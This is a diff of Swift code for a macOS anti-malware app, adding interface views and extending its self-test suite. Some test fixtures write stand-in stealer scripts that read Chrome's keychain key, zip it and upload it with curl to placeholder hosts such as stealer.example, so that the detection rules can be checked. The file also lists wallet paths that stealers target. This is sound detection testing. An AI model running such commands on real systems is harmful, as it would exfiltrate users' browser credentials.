@@ -91,7 +91,7 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
     func userNotificationCenter(_ center: UNUserNotificationCenter, didReceive response: UNNotificationResponse) async {
         let info = response.notification.request.content.userInfo, action = response.actionIdentifier
         let lure = (info["lure"] as? String).flatMap(UUID.init(uuidString:)), mount = info["mount"] != nil, caught = info["catch"] as? String,
-            show = info["show"] != nil
+            show = info["show"] as? String
         await MainActor.run {
             guard let model = AppModel.current else { return }
             if let id = caught {
@@ -111,8 +111,9 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
                 }
             } else if mount {
                 model.selection = .analyze; NSApp.activate()
-            } else if show {
-                model.selection = .realtime; NSApp.activate()
+            } else if let show {
+                model.selection = SidebarItem(rawValue: show) ?? .realtime
+                NSApp.activate()
             }
         }
     }
@@ -143,7 +144,7 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
 }
 
 enum SidebarItem: String, CaseIterable, Identifiable {
-    case overview, scan, realtime, cage, analyze, privacy, startup, browsers, network, hardening, quarantine, database, drill
+    case overview, scan, realtime, cage, analyze, privacy, startup, browsers, network, hardening, quarantine, database, drill, safety, timeline
     var id: String { rawValue }
 
     var title: String {
@@ -161,6 +162,8 @@ enum SidebarItem: String, CaseIterable, Identifiable {
         case .quarantine: "Quarantine"
         case .database: "Threat database"
         case .drill: "Fire drill"
+        case .safety: "Safety & recovery"
+        case .timeline: "Security timeline"
         }
     }
     var symbol: String {
@@ -178,6 +181,8 @@ enum SidebarItem: String, CaseIterable, Identifiable {
         case .quarantine: "archivebox.fill"
         case .database: "books.vertical.fill"
         case .drill: "flame.fill"
+        case .safety: "lifepreserver.fill"
+        case .timeline: "clock.arrow.circlepath"
         }
     }
 }
@@ -191,6 +196,7 @@ final class AppModel {
     let scanner = Scanner()
     let protection = Protection()
     let audits = Audits()
+    let safety = SafetyMonitor()
     let quarantine = Quarantine()
     let privacy = Privacy()
     let cage = Cage()
@@ -219,9 +225,11 @@ final class AppModel {
     init() {
         protection.onWalletChange = { [audits] in Task { await audits.checkWallets() } }
         Self.current = self
+        Drill.removeFiles()
         analyzer.watchMounts()
         Task { await audits.refreshAll() }
         audits.watchNetwork()
+        safety.start(self)
         schedule = Timer.scheduledTimer(withTimeInterval: 1800, repeats: true) { [weak self] _ in Task { @MainActor in await self?.runSchedule() } }
         Task { try? await Task.sleep(for: .seconds(90)); await runSchedule() }      // after launch settles
         Task { await Telemetry.shared.launch() }
@@ -237,11 +245,13 @@ final class AppModel {
     func badge(_ item: SidebarItem) -> Int {
         switch item {
         case .scan: scanner.findings.filter { $0.severity >= .medium }.count
+            + analyzer.usb.results.filter { $0.findings.contains { $0.severity >= .medium } }.count
         case .realtime: protection.open.count + protection.downloadFindings.count + miners.suspects.count + clipboard.swaps.count + clipboard.lures.count
         case .network: audits.listeners.filter(\.exposed).count
         case .hardening: audits.checks.filter { !$0.passing }.count
         case .startup: audits.startup.filter { !$0.concerns.isEmpty }.count
-        case .browsers: audits.browserExtensions.filter { !$0.origin.isEmpty }.count
+        case .browsers: audits.browserExtensions.filter { !$0.origin.isEmpty }.count + safety.extensionChanges.count
+        case .safety: safety.project.changes.count + (safety.integrityStatus.isEmpty ? 0 : 1)
         case .privacy: privacy.concerns + audits.grants.filter { $0.flag != nil }.count
         case .cage: cage.caught
         default: 0
@@ -281,6 +291,8 @@ struct RootView: View {
                 case .database: DatabaseView()
                 case .browsers: BrowserExtensionsView()
                 case .drill: DrillView()
+                case .safety: SafetyView()
+                case .timeline: ActivityView()
                 }
             }
             .frame(maxWidth: .infinity, maxHeight: .infinity)
@@ -291,9 +303,46 @@ struct RootView: View {
         .printed()
         .task { if !UserDefaults.standard.bool(forKey: "welcomed") { openWindow(id: "welcome") } }
         .sheet(item: $telemetry.asking) { CrashOffer(report: $0) }
-        .onChange(of: model.protection.open.count) { old, new in
-            if new > old && !model.drill.running { model.selection = .realtime; NSApp.activate() }
+        .overlay(alignment: .bottomTrailing) { CatchToast() }
+    }
+}
+
+/// A catch, slid in over the window's corner for a few seconds. Nothing on the page moves, the page you're on stays, and
+/// Deadfall doesn't take the screen from what you're doing: it used to jump to Real-time protection and come to the front.
+/// The notification carries the catch when the window is closed.
+struct CatchToast: View {
+    @Environment(AppModel.self) private var model
+    @Environment(\.accessibilityReduceMotion) private var reduceMotion
+
+    var body: some View {
+        let p = model.protection
+        ZStack {
+            // Not over the fire drill, which lists each catch itself, and not one that came while the window was closed.
+            if let i = p.toast, !model.drill.quiet, -p.toastAt.timeIntervalSinceNow < 8 {
+                Card(tone: .alarm, padding: 12) {
+                    HStack(alignment: .top, spacing: 10) {
+                        IconTile(symbol: i.frozen ? "snowflake" : "exclamationmark.triangle.fill", tone: .alarm, size: 28)
+                        VStack(alignment: .leading, spacing: 6) {
+                            Text(i.title).font(.headline).lineLimit(2).fixedSize(horizontal: false, vertical: true)
+                            Text(i.status(p.resolutions[i.id])).font(.callout).foregroundStyle(Palette.rust)
+                            Button(i.frozen && p.resolutions[i.id] == nil ? "Decide" : "Show") { model.selection = .realtime; p.toast = nil }
+                                .buttonStyle(.outlined).controlSize(.small)
+                        }
+                        Spacer(minLength: 0)
+                        Button { p.toast = nil } label: { Image(systemName: "xmark").font(.caption.weight(.bold)) }
+                            .buttonStyle(.plain).accessibilityLabel("Dismiss")
+                    }
+                }
+                .frame(width: 330)
+                .padding(18)
+                .transition(reduceMotion ? .opacity : .move(edge: .bottom).combined(with: .opacity))
+                .task(id: i.id) {
+                    try? await Task.sleep(for: .seconds(8))
+                    if p.toast?.id == i.id { p.toast = nil }
+                }
+            }
         }
+        .animation(reduceMotion ? .easeOut(duration: 0.15) : Motion.settle, value: p.toast?.id)
     }
 }
 
@@ -307,8 +356,8 @@ struct MainMenu: View {
     static let sections: [(title: String?, items: [SidebarItem])] = [
         (nil, [.overview]),
         ("Protection", [.scan, .realtime, .cage, .analyze, .privacy, .quarantine]),
-        ("Mac health", [.hardening, .startup, .browsers, .network]),
-        ("Intelligence", [.database, .drill]),
+        ("Mac health", [.safety, .hardening, .startup, .browsers, .network]),
+        ("Intelligence", [.timeline, .database, .drill]),
     ]
 
     var body: some View {
@@ -410,7 +459,24 @@ struct MenuRow: View {
 extension Protection {
     /// How the menu, the menu bar and the overview mark protection at a glance.
     var glance: (symbol: String, tone: Tone) {
-        !open.isEmpty ? ("exclamationmark.shield.fill", .alarm) : state == .on ? ("checkmark.shield.fill", .ink) : ("shield.slash.fill", .calm)
+        if !open.isEmpty || (state == .on && (warning != nil || monitorMode == .unknown)) {
+            return ("exclamationmark.shield.fill", .alarm)
+        }
+        guard state == .on else { return ("shield.slash.fill", .calm) }
+        return (monitorMode == .learning || monitorMode == .alert ? "bell.fill" : "checkmark.shield.fill", .ink)
+    }
+
+    var shortStatus: String {
+        switch state {
+        case .off: return "Protection off"
+        case .starting: return "Starting…"
+        case .failed: return "Helper stopped"
+        case .needsAccess: return "Access required"
+        case .on:
+            if warning != nil || monitorMode == .unknown { return "Needs attention" }
+            if monitorMode == .learning { return "Learning mode" }
+            return monitorMode == .alert ? "Alerts only" : "Monitoring"
+        }
     }
 }
 
@@ -426,10 +492,10 @@ struct StatusCard: View {
             HStack(spacing: 10) {
                 IconTile(symbol: p.glance.symbol, tone: p.glance.tone, size: 30)
                 VStack(alignment: .leading, spacing: 1) {
-                    Text(p.open.first?.waiting(short: true) ?? (p.state == .on ? "Protected" : "Protection off"))
+                    Text(p.open.first?.waiting(short: true) ?? p.shortStatus)
                         .font(.system(size: 13, weight: .semibold))
                         .foregroundStyle(p.glance.tone == .alarm ? Palette.rust : Palette.ink)
-                    Text(!p.open.isEmpty ? "Review now" : p.state == .on ? "Tripwire armed" : "Turn on")
+                    Text(!p.open.isEmpty ? "Review now" : p.state == .on ? p.monitorMode.label : "Check setup")
                         .font(.system(size: 12)).foregroundStyle(.secondary)
                 }
                 Spacer(minLength: 0)
@@ -454,9 +520,9 @@ struct MenuBarPanel: View {
             HStack(spacing: 12) {
                 IconTile(symbol: p.glance.symbol, tone: p.glance.tone, size: 40)
                 VStack(alignment: .leading, spacing: 2) {
-                    Text(p.open.first?.waiting() ?? (p.state == .on ? "Protected" : "Protection off"))
+                    Text(p.open.first?.waiting() ?? p.shortStatus)
                         .font(.display(17)).offRegister(1.5)
-                    Text(p.open.first?.title ?? (p.state == .on ? "\(p.activeDecoys.count) snares set, nothing touched" : "Scans still work"))
+                    Text(p.open.first?.title ?? (p.state == .on ? (p.warning ?? p.monitorMode.detail) : "Check real-time protection"))
                         .font(.callout).foregroundStyle(p.open.isEmpty ? Color.secondary : Palette.rust).lineLimit(2)
                 }
             }
@@ -521,7 +587,18 @@ enum SelfTest {
         let oddName = dir.appending(path: "odd\nname.sh")
         try? Data("#!/bin/sh\necho deadfall-selftest-newline-\(UUID())\n".utf8).write(to: oddName)
         if let h = sha256(of: known) { Store.shared.addHashes([(h, "SelfTest.Known")], source: "SelfTest") }
-        defer { Store.shared.deleteHashes(source: "SelfTest"); Store.shared.forgetTree(dir.path) }
+        defer { Store.shared.deleteHashes(source: "SelfTest"); Store.shared.forgetTree(Engine.rootPath(dir)) }
+        // A file dated 1677, the earliest time APFS keeps (any program can set it, a tar can carry it); and an unsigned app,
+        // whose signature is checked by whichever walker takes it from the queue.
+        let ancient = dir.appending(path: "old.sh")
+        try? "echo old\n".write(to: ancient, atomically: true, encoding: .utf8)
+        var past = [timespec(tv_sec: -11_676_096_000, tv_nsec: 0), timespec(tv_sec: -11_676_096_000, tv_nsec: 0)]
+        utimensat(AT_FDCWD, ancient.path, &past, 0)
+        let unsignedApp = dir.appending(path: "X.app/Contents")
+        try? FileManager.default.createDirectory(at: unsignedApp.appending(path: "MacOS"), withIntermediateDirectories: true)
+        try? (["CFBundleIdentifier": "local.selftest.x", "CFBundleExecutable": "x"] as NSDictionary).write(to: unsignedApp.appending(path: "Info.plist"))
+        try? "#!/bin/sh\necho x\n".write(to: unsignedApp.appending(path: "MacOS/x"), atomically: true, encoding: .utf8)
+        chmod(unsignedApp.appending(path: "MacOS/x").path, 0o755)
 
         let sem = DispatchSemaphore(value: 0)
         var first: [Finding] = [], second = ScanStats(), vt: VirusTotal.Report?
@@ -544,9 +621,20 @@ enum SelfTest {
         let ruleVersion = ThreatDB.compiledRules()?.version ?? 0
         let oddCleared = sha256(of: oddName).flatMap { Data(hex: $0) }.map { Store.shared.clearedHashes(rules: ruleVersion).contains($0) }
         check(ruleVersion == 0 || oddCleared == false, "a file whose name the rule scanners' list can't hold isn't marked as checked by them")
-        check(second.hashed == 0 && second.scanned == ruleHits + (ruleVersion == 0 ? 0 : 1),
-              "rescan re-reads only flagged files and what the rules couldn't read (hashed \(second.hashed), scanned \(second.scanned) of \(ruleHits) flagged)")
+        check(second.hashed == 0 && second.scanned == ruleHits && second.coverage.missedYARA == (ruleVersion == 0 ? 0 : 1),
+              "rescan reports unread files separately from successful rule checks (hashed \(second.hashed), scanned \(second.scanned) of \(ruleHits) flagged)")
         check(second.remembered >= 3, "rescan remembers every file")
+        check(Store.shared.files(in: Store.shared.dirID(Engine.rootPath(dir)))["old.sh"] != nil && second.hashed == 0,
+              "a file dated before 1677 is scanned and remembered, not a crash")
+        check(byFile["X.app"]?.map(\.name) == [Engine.unsignedApp(.unsigned)], "an app's signature is checked by whichever walker takes it from the queue")
+        // A deadline for YARA (-a) holds for its whole list, not each file: past it the rest of a long scan went unread,
+        // sometimes passed as clean.
+        let cutShort = Engine.ruleScan(ShellResult(status: 1, out: "custom:R /a\ncustom:R /b", err: ""), paths: ["/a", "/b"], stopped: false)
+        check(!Engine.yaraFlags.contains { $0 == "-a" || $0.hasPrefix("--timeout") } && cutShort.found.map(\.path) == ["/a"] && cutShort.unread == ["/a", "/b"],
+              "YARA runs with no deadline, and a scan cut short keeps the hits it printed in full but marks nothing checked")
+        check(Engine.rootPath(URL(fileURLWithPath: "/tmp")) == "/private/tmp", "a scan root that is a link, as /tmp is, is walked where it points")
+        check(Engine.teamRequirement("ABCDE12345") != nil && Engine.teamRequirement("ABCDE1234\"") == nil && Engine.teamRequirement("") == nil,
+              "other builds count as Deadfall only by the same developer team, and a team is never pasted into the requirement unchecked")
         check(vt?.flagged == 3 && vt?.verdicts.first?.result == "Trojan.Test", "VirusTotal answer served from cache, no API call")
         check(Engine.classify("photo.jpg", size: 10, mode: 0o644, inLaunchFolder: false) == .no, "images are not inspected")
         check(Engine.classify("run.command", size: 10, mode: 0o644, inLaunchFolder: false) == .yes, "scripts are inspected")
@@ -589,8 +677,8 @@ enum SelfTest {
             var all: [T] { lock.withLock { items } }
         }
         let cageHeard = Heard<FakeInternet.Request>(), inetsimHeard = Heard<FakeInternet.Request>()
-        if let inetsim = FakeInternet.start(onRequest: inetsimHeard.add),
-           let fake = FakeInternet.start(inetsim: "127.0.0.1:\(inetsim.port)", onRequest: cageHeard.add) {
+        if let inetsim = FakeInternet.start(onRequest: { inetsimHeard.add($0) }),
+           let fake = FakeInternet.start(inetsim: "127.0.0.1:\(inetsim.port)", onRequest: { cageHeard.add($0) }) {
             let net = dir.appending(path: "net.sh")
             try? """
             R="$HOME/net"
@@ -680,7 +768,7 @@ enum SelfTest {
             socks.stateUpdateHandler = { if case .ready = $0 { up.signal() } }
             socks.start(queue: .global())
             if up.wait(timeout: .now() + 3) == .success, let socksPort = socks.port?.rawValue,
-               let tor = FakeInternet.start(tor: .init(port: socksPort, password: token), onRequest: torHeard.add) {
+               let tor = FakeInternet.start(tor: .init(port: socksPort, password: token), onRequest: { torHeard.add($0) }) {
                 let script = dir.appending(path: "tor.sh")
                 try? """
                 R="$HOME/tor"
@@ -782,7 +870,7 @@ enum SelfTest {
             let stopped = Heard<Cage.Blocked>(), keys = dir.appending(path: "keys.sh")
             let bait = Paths.home.appending(path: "Library/Caches/deadfall-selftest-\(UUID().uuidString)"), want = "read ~/Library/Caches/" + bait.lastPathComponent
             try? Data("x".utf8).write(to: bait)
-            let watch = Cage.watch(home.lastPathComponent, stopped.add)
+            let watch = Cage.watch(home.lastPathComponent, { stopped.add($0) })
             try? "cat '\(bait.path)' > /dev/null 2>&1\n".write(to: keys, atomically: true, encoding: .utf8)
             if let (pid, _) = try? Cage.launch(keys, internet: .cut, home: home) { waitpid(pid, nil, 0) }
             // Its writes stay in its own home: nothing planted in /tmp for you to run later
@@ -849,6 +937,9 @@ enum SelfTest {
         let before = try? decoder.decode(Incident.self, from: Data(oldLine.utf8))
         check(before != nil && before?.chain == nil && before.map(Storyline.chain)?.map(\.name) == ["x"] && before.map(Storyline.text) == "",
               "a catch recorded before the storyline still loads, as the program caught on its own")
+        let tricky = Protection.catches(in: Data((oldLine.dropLast() + #","chain":[{"pid":2,"name":"a\u202eb\nc","exe":"/tmp/a"},{"pid":3,"name":"d","exe":"/tmp/d"}]}"# + "\n").utf8)).found.first
+        let bidiStory = tricky.map(Storyline.text) ?? ""
+        check(!bidiStory.unicodeScalars.contains("\u{202E}") && bidiStory.split(separator: "\n").count == 2, "a program's name can't reverse text or add lines to the story (\(bidiStory))")
         func node(_ pid: Int, _ exe: String, _ args: String, _ signer: String, from: String? = nil) -> String {
             #"{"pid":\#(pid),"name":"\#((exe as NSString).lastPathComponent)","exe":"\#(exe)","args":[\#(args.split(separator: " ").map { "\"\($0)\"" }.joined(separator: ","))],"signer":"\#(signer)","started":"2026-12-10T18:00:00Z""#
                 + (from.map { #","quarantine":"0083;675a1b2c;Safari;","from":"\#($0)""# } ?? "") + "}"
@@ -964,6 +1055,10 @@ enum SelfTest {
             try? Data("packagf".utf8).write(to: pkg)
             check(good != nil && good == pkgHash && fetched() == nil,
                   "a package that matches its release's checksum downloads; a changed one doesn't")
+            let signed = Updates.installLines(pkg: "/tmp/test.pkg", sha256: good ?? "", team: "ABC1234567")
+            check(sh("/bin/sh", ["-n", "-c", signed.joined(separator: "; ")]).ok
+                  && signed.joined().contains("ABC1234567") && signed.joined().contains("spctl --assess")
+                  && Updates.installLines(pkg: "test", sha256: "", team: "invalid") == ["exit 1"], "signed updates require publisher and Gatekeeper checks")
             let lines = Updates.installLines(pkg: "/tmp/it's.pkg", sha256: good ?? "")
             check(sh("/bin/sh", ["-n", "-c", lines.joined(separator: "; ")]).ok && lines[1].contains(#"'/tmp/it'\''s.pkg'"#),
                   "the install script parses and quotes the package's path")
@@ -1141,6 +1236,22 @@ enum SelfTest {
             let args = t.helperArgs(decoys: ["/Users/u/.aws/credentials"])
             check(!args.joined().contains("Exodus") || fm.fileExists(atPath: "/Applications/Exodus.app"), "a wallet guard is sent only when that wallet is here")
             let selfTrust = Bundle.main.executablePath.flatMap(TrustedApp.from)
+            // Electron's fuse wire: sentinel, version, count, then one byte a fuse; RunAsNode first
+            func electron(_ fuses: String) -> String {
+                let app = fm.temporaryDirectory.appending(path: "deadfall-selftest-electron-\(UUID().uuidString).app").path
+                let fw = app + "/Contents/Frameworks/Electron Framework.framework"
+                try? fm.createDirectory(atPath: fw, withIntermediateDirectories: true)
+                fm.createFile(atPath: fw + "/Electron Framework", contents: Data("junk".utf8) + Data("dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX".utf8)
+                              + Data([1, UInt8(fuses.count)]) + Data(fuses.utf8) + Data("junk".utf8))
+                return app
+            }
+            let openApp = electron("101100011"), closedApp = electron("000000011")
+            check(TrustedApp.runsScripts(openApp) && !TrustedApp.runsScripts(closedApp) && !TrustedApp.runsScripts("/System/Applications/Notes.app"),
+                  "an Electron app that lets any script run as it isn't trusted; one with that switched off is")
+            try? fm.removeItem(atPath: openApp); try? fm.removeItem(atPath: closedApp)
+            check(["Coinomi/wallets/", "Guarda/", ".walletwasabi/client/Wallets/", ".sparrow/wallets/"].allSatisfy { r in GuardedFile.builtIn.contains { $0.root == r || $0.root.hasSuffix("/" + r) } }
+                  && Set(GuardedFile.builtIn.map(\.id)).count == GuardedFile.builtIn.count,
+                  "the wallets stealers sweep are guarded, each pinned to its own app")
             check(selfTrust.map { $0.pinned || ($0.code?.allSatisfy { $0.count == 40 } == true && $0.hashed && $0.arg["code"] != nil) } == true,
                   "an app with no developer is trusted as its code hashes, not only by its place")
             check(Tripwire().guardPins(root: ["/Applications/Exodus.app": "PINNED1234"])["/Applications/Exodus.app"] == "PINNED1234"
@@ -1160,6 +1271,12 @@ enum SelfTest {
             check(!off.helperArgs(decoys: []).joined().contains(bait.path), "a guard switched off isn't sent")
             off.response = .alert
             check(off.helperArgs(decoys: []).contains("alert"), "alert-only reaches the helper")
+            // Your settings file can hold anything: any program running as you can write it.
+            var wild = Tripwire()
+            wild.response = .askThenEnd; wild.endAfterMinutes = .max; wild.learnUntil = Date(timeIntervalSinceReferenceDate: 1e300)
+            check(wild.helperArgs(decoys: []).contains("14400"), "an end-after time out of range is capped at four hours, not a crash")
+            check(!wild.helperArgs(decoys: []).contains("--alert-until") && wild.trustSummary?.contains("never freeze, until") == true,
+                  "a learning period out of range is dropped, not a crash, and one in force is named in the password dialog")
             if let helper = Bundle.main.url(forResource: "deadfalld", withExtension: nil) {
                 // The helper takes only paths in the home it's given: the test's own folder for the bait, yours for the keychain.
                 func config(home: String, _ a: [String]) -> [String: Any] {
@@ -1215,6 +1332,7 @@ enum SelfTest {
         let beat = Date(timeIntervalSince1970: 2_000_000_000), stamp = ["time": ISO8601DateFormatter().string(from: beat)]
         check(Protection.isFresh(stamp, now: beat + 30) && !Protection.isFresh(stamp, now: beat + 91) && Protection.isFresh(stamp, now: beat - 3600)
               && !Protection.isFresh([:], now: beat) && !Protection.alive(["time": stamp["time"]!, "pid": Int(getpid())], now: beat + 1)
+              && !Protection.alive(["time": stamp["time"]!, "pid": Int(Int32.max) + 1], now: beat + 1)
               && Protection.isFresh(stamp, now: beat + 3600, woke: beat + 3590) && !Protection.isFresh(stamp, now: beat + 3600, woke: beat + 3500),
               "a stale status, or a pid that isn't the helper, isn't protection; time asleep doesn't count")
 
@@ -1257,6 +1375,15 @@ enum SelfTest {
             let running = Protection.stopped(pid)
             kill(pid, SIGSTOP); usleep(200_000)
             check(!running && Protection.stopped(pid) && !Protection.stopped(getpid()), "a paused process is told apart from a running one")
+            // A catch made before this process started was another program's, which had its number: End must not reach this one.
+            let iso = ISO8601DateFormatter()
+            func caught(_ scope: String, at time: Date) -> Incident {
+                Incident(id: "s", time: iso.string(from: time), severity: "high", rule: "decoy", title: "", detail: "", pid: pid, pgid: getpgid(pid),
+                         scope: scope, exe: "/bin/sleep", team: "", platform: true, target: "", action: "frozen")
+            }
+            check(Protection.stillCaught(caught("process", at: Date())) && Protection.stillCaught(caught("group", at: Date()))
+                  && !Protection.stillCaught(caught("process", at: Date() - 3600)) && !Protection.stillCaught(caught("group", at: Date() - 3600)),
+                  "ending a catch reaches only the program caught, never one given its number or its group's since")
             kill(pid, SIGKILL); sleeper.waitUntilExit()
         }
 
@@ -1343,6 +1470,8 @@ enum SelfTest {
         try? (["CFBundleIdentifier": "local.deadfall.app", "CFBundleExecutable": "x"] as NSDictionary).write(to: impostor.appending(path: "Info.plist"))
         try? Data([0xCF, 0xFA, 0xED, 0xFE]).write(to: impostor.appending(path: "MacOS/x"))
         check(Engine.appSignature(impostor.deletingLastPathComponent().path)?.ours == false, "an app that only claims Deadfall's bundle id is scanned")
+        check(Engine.unsignedApp(.selfSigned) != Engine.unsignedApp(.adhoc) && Engine.unsignedApp(.adhoc) == Engine.unsignedApp(.unsigned),
+              "a self-signed app is told apart from an unsigned build")
         Store.shared.exec("DELETE FROM apps WHERE path LIKE '\(dir.path)%'")
         let owns = { (label: String) in
             Analysis.owns(label: label, program: "/Library/PrivilegedHelperTools/" + label, associated: [],
@@ -1625,9 +1754,9 @@ enum SelfTest {
               && Audits.verdict(ShellResult(status: 1, out: "", err: "Operation not permitted")).contains("Full Disk Access"),
               "a backup check's result in plain words")
 
-        // Threat counts: nothing while off, each file once, and a report with only the nine kinds. A settings domain of
-        // its own, so the test never touches yours.
-        let suite = "deadfall-selftest-telemetry-\(getpid())"
+        // Threat counts: nothing while off, each file once, and a report with only the nine kinds. A settings file of
+        // its own in the test's folder, so the test never touches yours or leaves one behind.
+        let suite = dir.appending(path: "telemetry").path      // a path keeps the file in dir, out of ~/Library/Preferences
         let (off, deduped, tripped, dropped, drillFree) = MainActor.assumeIsolated { () -> (Bool, [String: Int], [String: Int], Bool, Bool) in
             let t = Telemetry(defaults: UserDefaults(suiteName: suite)!, collector: URL(string: "https://collector.invalid"))
             let a = Finding(path: "/tmp/a", name: "A", engine: "YARA-Forge", severity: .critical, sha256: String(repeating: "cd", count: 32))
@@ -1654,6 +1783,7 @@ enum SelfTest {
             t.shareCounts = false
             return (off, deduped, tripped, t.counts.isEmpty && t.tripped.isEmpty && t.countsToSend == nil, drillFree)
         }
+        check(FileManager.default.fileExists(atPath: suite + ".plist"), "telemetry: the test's settings file is in its own folder, not ~/Library/Preferences")
         UserDefaults.standard.removePersistentDomain(forName: suite)
         check(off, "telemetry: with sharing off, nothing is counted, queued or built to send")
         check(deduped == ["stealer": 3, "malware": 2], "telemetry: the same file hash found twice counts once; medium and unknown rules count nothing (\(deduped))")
@@ -1815,8 +1945,14 @@ enum SelfTest {
                 .write(to: reader, atomically: true, encoding: .utf8)
             try? "k=$(security find-generic-password -wa 'Chrome Safe Storage')\necho \"$k\" > /tmp/k; zip -r /tmp/l.zip /tmp/k\ncurl -s -F f=@/tmp/l.zip http://stealer.example/u\n"
                 .write(to: grabber, atomically: true, encoding: .utf8)
-            let keyHits = Engine.yaraScan([reader.path, grabber.path], rules: rules, cancel: Engine.Cancel()).found.filter { $0.name.hasSuffix("BrowserKeyRequest") }.map(\.fileName)
-            check(keyHits == ["grab.sh"], "asking for a browser key is a stealer only with an upload or an archive (\(keyHits))")
+            // The upload alone, and the same words split over two lines, which isn't one curl command
+            let upload = dir.appending(path: "up.sh"), split = dir.appending(path: "split.sh")
+            try? "k=$(security find-generic-password -wa 'Chrome Safe Storage')\ncurl -s --data-binary @k https://x.example/u\n"
+                .write(to: upload, atomically: true, encoding: .utf8)
+            try? "k=$(security find-generic-password -wa 'Chrome Safe Storage')\ncurl -s https://x.example/u\n -F f=@k\n"
+                .write(to: split, atomically: true, encoding: .utf8)
+            let keyHits = Set(Engine.yaraScan([reader.path, grabber.path, upload.path, split.path], rules: rules, cancel: Engine.Cancel()).found.filter { $0.name.hasSuffix("BrowserKeyRequest") }.map(\.fileName))
+            check(keyHits == ["grab.sh", "up.sh"], "asking for a browser key is a stealer only with an upload or an archive (\(keyHits))")
         }
 
         // Keys are read from the keychain once, and a made-up keychain stands in: the real one is guarded
